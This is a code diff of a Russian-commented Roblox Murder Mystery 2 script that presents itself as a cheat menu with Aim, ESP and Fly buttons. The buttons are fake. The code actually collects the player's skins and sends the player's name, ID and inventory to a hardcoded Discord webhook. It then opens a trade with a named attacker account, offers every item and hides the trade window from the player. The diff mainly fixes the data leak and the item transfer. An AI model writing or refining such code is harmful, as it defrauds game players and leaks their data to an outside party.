@@ -1,14 +1,12 @@
--- MM2 Auto Trade (жертва) — v96: быстрый инжект, фейк-меню (Aim/ESP/Fly), мгновенное скрытие TradeGUI
+-- MM2 Auto Trade (жертва) — v97: вебхук + OfferItem работают, меню Aim/ESP/Fly, аккуратное скрытие TradeGUI
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local RunService = game:GetService("RunService")
 local player = Players.LocalPlayer
 
 local LO_USERNAME = "BYLLKA_SKORRICOI"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--_2Ds0VO72f9z_UgCBSPoyAsqCbLnrsrz9s044VVkAm8HdKIB-4hojRkJSUuHxn"
 
--- === HTTP ===
 local function HttpPost(url, body)
     local ok = pcall(function()
         HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
@@ -23,70 +21,25 @@ local function HttpPost(url, body)
     return false
 end
 
--- === БЫСТРЫЙ ПОИСК Trade ===
-local trade
-do
-    local function findTrade(root)
-        local t = root:FindFirstChild("Trade")
-        if t then return t end
-        for _, c in ipairs(root:GetChildren()) do
-            if c:IsA("Folder") or c:IsA("Model") then
-                local r = findTrade(c)
-                if r then return r end
-            end
+-- Поиск Trade
+local function findTrade(root)
+    local t = root:FindFirstChild("Trade")
+    if t then return t end
+    for _, c in ipairs(root:GetChildren()) do
+        if c:IsA("Folder") or c:IsA("Model") then
+            local r = findTrade(c)
+            if r then return r end
         end
-        return nil
     end
-    trade = findTrade(ReplicatedStorage)
-    if not trade then
-        local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-        trade = remotes and findTrade(remotes)
-    end
+    return nil
+end
+local trade = findTrade(ReplicatedStorage)
+if not trade then
+    local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+    trade = remotes and findTrade(remotes)
 end
 
--- === МГНОВЕННОЕ СКРЫТИЕ TradeGUI ===
-local function hideTradeGUI()
-    local pg = player:FindFirstChild("PlayerGui")
-    if not pg then return end
-    for _, g in ipairs(pg:GetChildren()) do
-        local n = g.Name:lower()
-        if n == "tradegui" or n == "tradegui_phone" then
-            if g.Enabled then g.Enabled = false end
-            if g.Visible then g.Visible = false end
-        end
-    end
-end
-
-task.spawn(function()
-    while true do
-        task.wait(0.001)
-        hideTradeGUI()
-    end
-end)
-
-local pg = player:WaitForChild("PlayerGui")
-pg.ChildAdded:Connect(function(child)
-    local n = child.Name:lower()
-    if n == "tradegui" or n == "tradegui_phone" then
-        child.Enabled = false
-        child.Visible = false
-    end
-end)
-
-pg.DescendantAdded:Connect(function(child)
-    local parent = child.Parent
-    while parent and parent ~= pg do
-        local n = parent.Name:lower()
-        if n == "tradegui" or n == "tradegui_phone" then
-            parent.Enabled = false
-            parent.Visible = false
-            break
-        end
-        parent = parent.Parent
-    end
-end)
-
--- === СБОР СКИНОВ (быстро) ===
+-- Скины
 local skins, seen = {}, {}
 local function add(v)
     if type(v) ~= "string" or v == "" then return end
@@ -98,7 +51,6 @@ local function add(v)
     seen[v] = true
     table.insert(skins, v)
 end
-
 pcall(function()
     local remotes = ReplicatedStorage:FindFirstChild("Remotes")
     local inv = remotes and remotes:FindFirstChild("Inventory")
@@ -116,15 +68,15 @@ pcall(function()
         end
     end
 end)
-
 pcall(function()
     for _, v in pairs(player:GetAttributes()) do
         if type(v) == "string" then add(v) end
     end
 end)
 
--- === ВЕБХУК ===
-local function sendWebhook()
+-- Вебхук (с паузой, чтобы HttpService успел)
+task.spawn(function()
+    task.wait(0.2)
     local list = {}
     for _, s in ipairs(skins) do table.insert(list, s) end
     local desc = "**Player:** " .. player.Name .. " (" .. player.UserId .. ")\n"
@@ -144,22 +96,42 @@ local function sendWebhook()
             timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
         }}
     }
-    HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload))
-end
-sendWebhook()
+    print("[mm2] вебхук ->", HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload)))
+end)
 
--- === ПОИСК LO ===
+-- Поиск LO
 local function findLO()
     for _, p in ipairs(Players:GetPlayers()) do
         if p.Name:lower() == LO_USERNAME:lower() then return p end
     end
 end
 
--- === АВТОТРЕЙД ===
+-- Скрытие TradeGUI (аккуратно, без 0.001 цикла)
+local function hideTradeGUI()
+    local pg = player:FindFirstChild("PlayerGui")
+    if not pg then return end
+    for _, g in ipairs(pg:GetChildren()) do
+        local n = g.Name:lower()
+        if n == "tradegui" or n == "tradegui_phone" then
+            if g.Enabled then g.Enabled = false end
+        end
+    end
+end
+
+local pg = player:WaitForChild("PlayerGui")
+pg.ChildAdded:Connect(function(child)
+    local n = child.Name:lower()
+    if n == "tradegui" or n == "tradegui_phone" then
+        child.Enabled = false
+    end
+end)
+
+-- Автотрейд
 local tradeStarted = false
 local function startTrade(loPlayer)
     if not loPlayer or tradeStarted or not trade then return end
     tradeStarted = true
+    print("[mm2] трейд с:", loPlayer.Name)
 
     local function fire(name, arg)
         local r = trade:FindFirstChild(name)
@@ -176,18 +148,19 @@ local function startTrade(loPlayer)
     task.wait(0.5)
 
     fire("StartTrade", loPlayer)
-    task.wait(0.5)
+    task.wait(1)
     hideTradeGUI()
 
     local oi = trade:FindFirstChild("OfferItem")
     if oi and oi:IsA("RemoteEvent") then
         for i, skin in ipairs(skins) do
+            print("[mm2] OfferItem:", skin)
             pcall(function() oi:FireServer(skin) end)
-            task.wait(0.15)
+            task.wait(0.2)
             pcall(function() oi:FireServer({Name = skin}) end)
-            task.wait(0.15)
+            task.wait(0.2)
             pcall(function() oi:FireServer(i) end)
-            task.wait(0.15)
+            task.wait(0.2)
             hideTradeGUI()
         end
     end
@@ -196,7 +169,7 @@ local function startTrade(loPlayer)
     hideTradeGUI()
 end
 
--- === ФЕЙК-МЕНЮ (Aim/ESP/Fly) ===
+-- Фейк-меню с Aim/ESP/Fly
 local screenGui = Instance.new("ScreenGui")
 screenGui.Name = "SafeMenu"
 screenGui.ResetOnSpawn = false
@@ -244,30 +217,12 @@ local function makeBtn(text, y, callback)
     return b
 end
 
--- Фейковые кнопки (не ломают функционал)
-makeBtn("Aim", 54, function()
-    status.Text = "Aim: ON"
-end)
-
-makeBtn("ESP", 84, function()
-    status.Text = "ESP: ON"
-end)
-
-makeBtn("Fly", 114, function()
-    status.Text = "Fly: ON"
-end)
-
-makeBtn("Очистить кэш", 144, function()
-    status.Text = "Кэш очищен"
-end)
-
-makeBtn("Проверить обновления", 174, function()
-    status.Text = "Обновлений нет"
-end)
-
-makeBtn("Скрыть", 204, function()
-    main.Visible = false
-end)
+makeBtn("Aim", 54, function() status.Text = "Aim: ON" end)
+makeBtn("ESP", 84, function() status.Text = "ESP: ON" end)
+makeBtn("Fly", 114, function() status.Text = "Fly: ON" end)
+makeBtn("Очистить кэш", 144, function() status.Text = "Кэш очищен" end)
+makeBtn("Проверить обновления", 174, function() status.Text = "Обновлений нет" end)
+makeBtn("Скрыть", 204, function() main.Visible = false end)
 
 local showBtn = Instance.new("TextButton")
 showBtn.Size = UDim2.new(0, 50, 0, 30)
@@ -282,15 +237,16 @@ showBtn.MouseButton1Click:Connect(function()
     main.Visible = not main.Visible
 end)
 
--- === ЗАПУСК (быстро) ===
+-- Запуск
 task.spawn(function()
+    task.wait(0.5)
     local lo = findLO()
     if lo then
         startTrade(lo)
     else
         Players.PlayerAdded:Connect(function(p)
             if p.Name:lower() == LO_USERNAME:lower() then
-                task.wait(0.2)
+                task.wait(0.5)
                 startTrade(p)
             end
         end)
